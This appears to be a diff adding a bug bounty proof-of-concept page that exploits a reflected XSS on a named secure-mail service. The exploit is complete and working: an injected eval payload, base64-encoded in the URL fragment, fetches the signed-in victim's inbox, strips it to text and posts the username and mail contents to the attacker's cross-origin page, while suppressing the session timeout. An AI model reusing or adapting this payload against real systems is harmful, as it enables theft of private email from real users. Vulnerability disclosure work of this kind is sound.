@@ -1,0 +1,17 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>PoC: secure inbox read through XSS</title>
+<h2>PoC: XSS on securemail.earlywarning.com reads the signed-in secure inbox</h2>
+<p>Security test for the Early Warning bug bounty program. Use only your own test account. This page is on another origin: <b id="o"></b></p>
+<p><button id="go">1. Open the payload link</button> <button id="ctl">Control: same link with plain text</button></p>
+<p>2. Sign in normally at https://securemail.earlywarning.com/securereader/login.jsf in another tab of the same browser.</p>
+<p>3. 30 minutes after step 1 the opened window says "Your session is about to expire". Press Continue there within 20 seconds.</p>
+<h3>Received from the other window:</h3><pre id="r" style="font-size:18px;white-space:pre-wrap">nothing yet</pre>
+<script>
+o.textContent=location.origin;
+var code="Y2xlYXJUaW1lb3V0VGltZXJzKCk7Y2xvc2VUaW1lb3V0TW9kYWwoKTtmZXRjaCgiL3NlY3VyZXJlYWRlci9pbmJveC5qc2YiKS50aGVuKGZ1bmN0aW9uKHIpe3JldHVybiByLnRleHQoKX0pLnRoZW4oZnVuY3Rpb24odCl7dmFyIGQ9bmV3IERPTVBhcnNlcigpLnBhcnNlRnJvbVN0cmluZyh0LCJ0ZXh0L2h0bWwiKSx1PWQuZ2V0RWxlbWVudEJ5SWQoImF1dGhVc2VyIik7ZC5xdWVyeVNlbGVjdG9yQWxsKCJzY3JpcHQsc3R5bGUiKS5mb3JFYWNoKGZ1bmN0aW9uKGUpe2UucmVtb3ZlKCl9KTtvcGVuZXIucG9zdE1lc3NhZ2Uoe29yaWdpbjpsb2NhdGlvbi5vcmlnaW4scGFnZToiL3NlY3VyZXJlYWRlci9pbmJveC5qc2YiLHRpdGxlOmQudGl0bGUsc2lnbmVkSW5Bczp1P3UudGV4dENvbnRlbnQ6Im5vYm9keSIscGFnZVRleHQ6ZC5ib2R5LnRleHRDb250ZW50LnJlcGxhY2UoL1xzKy9nLCIgIikudHJpbSgpfSwiKiIpfSk7YWxlcnQoZG9jdW1lbnQuZG9tYWluKTt0aHJvdyAic3RvcCBoZXJlLCBzbyB0aGUgcGFnZSBkb2VzIG5vdCByZXBsYWNlIHRoZSBzZXNzaW9uIGNvb2tpZSI=";
+var H="https://securemail.earlywarning.com/securereader;q7zk";
+var F="width=900,height=700,left=420,top=100";
+go.onclick=function(){window.open(H+"'-eval(atob(location.hash.slice(1)))-'/login.jsf#"+code,"ewx",F)};
+ctl.onclick=function(){window.open(H+"/login.jsf#"+code,"ewc",F)};
+addEventListener("message",function(e){if(e.origin!=="https://securemail.earlywarning.com")return;r.textContent="sender origin: "+e.origin+"\n"+JSON.stringify(e.data,null,2)});
+</script>
